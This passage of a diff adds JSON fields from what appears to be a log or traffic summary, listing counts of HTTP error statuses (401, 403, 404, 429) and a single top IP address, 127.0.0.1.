+        "401": 15,
+        "403": 10,
+        "404": 4,
+        "429": 11
+      },
+      "top_ips": [
+        {
+          "count": 77,
+          "ip": "127.0.0.1"
+        }
+      ]
+    }
+  }
+}
